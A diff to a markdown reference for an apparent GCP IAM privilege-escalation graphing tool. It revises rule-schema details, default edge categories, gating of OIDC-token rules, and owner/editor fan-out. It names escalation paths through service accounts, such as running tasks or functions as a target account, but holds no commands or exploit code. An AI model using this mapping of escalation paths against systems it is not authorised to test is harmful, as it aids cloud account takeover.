+| `CREATE_CLOUDTASKS_TASK_ON_EXISTING_QUEUE_AS_SA` | `cloudtasksqueue` | Enqueue a task on an existing queue that runs as target SA |
+
+> **Note:** the old `IAP_TUNNEL_TO_VM_SA` rule is **no longer in the rule set** — do not re-add it from memory.
 
 ---
 
 ## Key Rules
 
 1. **`GCPIamCapability` is a combo-only construct.** It appears only in `via=capability` paths as the intermediate hop node. Single-perm rules go directly from `GCPIamSimpleBinding` to the target.
-2. **`via` is a combo-only field.** A `via` field on a single-perm rule is ignored by the parser.
+2. **`via` is allowed on single-perm rules, not combo-only.** It is parsed and honored on single-perm rules to steer the edge onto a real enumerated resource (`via: "resource"`) or a capability node (`via: "capability"`) instead of the scope node; 14 single-perm rules use it today. It is not ignored.
 3. **`via=resource` requires `on` in every `requires` group.** Without it, `hop_selector` is empty and the intermediate node resolves to the project scope instead of the target resource.
 4. **No rule has an `edge_type` field.** The edge kind for both hops in a combo rule equals the rule name. The parser defaults to the rule name when `edge_type` is absent.
 5. **`setIamPolicy` rules target scope nodes, not SA nodes.** `CAN_MODIFY_PROJECT_IAM` → `GCPProject`. `CAN_MODIFY_FOLDER_IAM` → `GCPFolder`. `CAN_MODIFY_ORG_IAM` → `GCPOrganization`.
 6. **`RunsAs` edge resolution and combo `act_as` resolution are independent.** The `act_as` group provides SA targets directly from IAM permission matches. `RunsAs` edges are topology edges in the final graph.
 7. **New `via=resource` resource types need `RunsAs` emission in stage 4.** Add a `_add_<resource>_runs_as_edges()` function and call it from `stage_4_resource_expansion.py`.
-8. **`CAN_READ_SECRET_DATA` is in `sensitive_resource_access`, not `priv_escalation`.** Both categories are loaded by default; omitting `--edge-categories` includes both.
+8. **`CAN_READ_SECRET_DATA` is in `sensitive_resource_access`, not `priv_escalation`.** Only `priv_escalation` loads by default; `sensitive_resource_access` is opt-in via `--edge-categories`. `CAN_READ_SECRET_DATA` is the one exception — it carries `default_include: true`, so it rides along in the default edge set while the rest of its category stays opt-in.
 
 ---
 
@@ -498,13 +524,13 @@ The relationship between the two:
 Rules with `"include_all_only": true` are suppressed in default output. They only fire when the user passes `--include-all`.
 
 **Use `include_all_only: true` for:**
-- Credentials that are scoped too narrowly to be a full GCP API token (OIDC tokens are audience-scoped; HMAC keys are Storage XML API only)
+- Credentials that are scoped too narrowly to be a full GCP API token (OIDC tokens are audience-scoped)
 - Escalation paths requiring uncommon conditions
 - High-noise low-signal rules
 
-**Default rules (no gating):** Rules that produce a full GCP OAuth2 access token, including `getAccessToken`, `signJwt`/`signBlob`-to-access-token exchange, Cloud Function/Cloud Run invocation, Cloud Build execution, and all CREATE-resource paths.
+**Default rules (no gating):** Rules that produce a full GCP OAuth2 access token, including `getAccessToken`, Cloud Function/Cloud Run invocation, and all CREATE-resource paths.
 
-**Currently gated rules:** `CAN_CREATE_SA_OIDC_TOKEN`, `CAN_CREATE_SA_HMAC_KEY`
+**Currently gated rule:** `CAN_CREATE_SA_OIDC_TOKEN` (the only `include_all_only` rule in the current set).
 
 ---
 
@@ -532,6 +558,8 @@ For `roles/owner` and `roles/editor` grants, individual dangerous-rule edges col
 
 The collapsed edge carries edge properties: `dangerous_rule_names`, `dangerous_edge_types`, `dangerous_rule_descriptions`.
 
+**Default fan-out restriction.** By default, `ROLE_OWNER` / `ROLE_EDITOR` edges fan out only to **service accounts** and **org/folder/project scope nodes** (`GCPServiceAccount`, `GCPOrganization`, `GCPFolder`, `GCPProject`). owner/editor both hold `iam.serviceAccounts.actAs` + `serviceAccountKeys.create`, so the real PE is the owner/editor → SA edge plus the self-grant-at-scope edge; those are kept. Their fan-out to non-identity resources (VMs, buckets, KMS keys, Cloud Run, etc.) is pure resource control and is **trimmed from the default graph** — pass `--include-resource-iam` to keep it.
+
 **Combo rules are EXEMPT from collapse.** `ROLE_OWNER` never replaces a `CREATE_AND_INVOKE_CLOUDFUNCTION_AS_SA` or `RESET_COMPUTE_STARTUP_SA` edge. Combo paths remain visible even when the grant source is `roles/owner`.
 
 ---
@@ -551,14 +579,14 @@ The `iam.serviceAccounts.actAs` permission can be granted at different scopes. T
 - Example: `roles/iam.serviceAccountUser` granted on `projects/example-project`
 
 **Cross-project SA** (SA in a different project than the resource):
-- Blocked by default (`same_project_sa_required: true` / `same_project_required: true`)
+- Blocked by default (`same_project_required: true`)
 - Override: `--cross-sa-project-allowed <project_ids>` — enable only for projects where `iam.disableCrossProjectServiceAccountUsage` is confirmed disabled
 
 ---
 
 ## setIamPolicy Target Resolution
 
-Rules for `setIamPolicy` permissions have **no `on` field**. The binding's own scope is the target.
+Rules for `setIamPolicy` permissions carry an `on` set to the **scope type** (`project` / `folder` / `org` / `service-account`), so the edge lands on the binding's own scope node (not on a separate resource).
 
 | Rule | Binding scope | Graph target node |
 | --- | --- | --- |
@@ -607,7 +635,7 @@ Combo:
   "act_as": { "permissions": ["iam.serviceAccounts.actAs"], "on": "service-account" },
   "edge": "MY_NEW_COMBO_RULE",
   "via": "capability",
-  "same_project_sa_required": true,
+  "same_project_required": true,
   "description": "...",
   "example_command": "..."
 }
@@ -665,9 +693,9 @@ Check:
 | --- | --- | --- |
 | `via=resource` requires group missing `on` field | `hop_selector` is empty; intermediate node resolves to project scope instead of the target resource | Add `"on": "<resource_token>"` to the `requires` group |
 | `via=resource` rule for a resource type with no `RunsAs` in stage 4 | Path fires but the terminal edge has no endpoint; the path is orphaned | Add `_add_<resource>_runs_as_edges()` to `stage_4_resource_expansion.py` |
-| Adding `edge_type` to a rule | The field does not exist in schema v3 rules; use `edge` for combo hop and leave terminal as default (= rule name) | Remove `edge_type`; set `edge` to the rule name |
+| Adding `edge_type` to a rule | The field does not exist in schema v5 rules; use `edge` for combo hop and leave terminal as default (= rule name) | Remove `edge_type`; set `edge` to the rule name |
 | Placing `CAN_READ_SECRET_DATA` in `priv_escalation` | Rule is in `sensitive_resource_access` by design; placing it elsewhere breaks category filtering | Use the correct category key |
-| `CAN_MODIFY_PROJECT_IAM` pointing at SA nodes | Wrong targets; the rule means "you can modify who has access to the project", not "you own SAs" | The rule has no `on` field — the binding's own scope (project) is the target |
+| `CAN_MODIFY_PROJECT_IAM` pointing at SA nodes | Wrong targets; the rule means "you can modify who has access to the project", not "you own SAs" | The rule's `on` is `"project"` — the binding's own scope (project) is the target |
 | `example_command` module name with wrong suffix | `modules run` fails with module-not-found | Verify exact module name in `module_mappings.json` before writing |
 | Permission missing from `og_permission_to_roles_map.json` | Rule silently skipped; no edges emitted | Run the mapping build script and merge output (see Adding a New Rule step 5) |
 
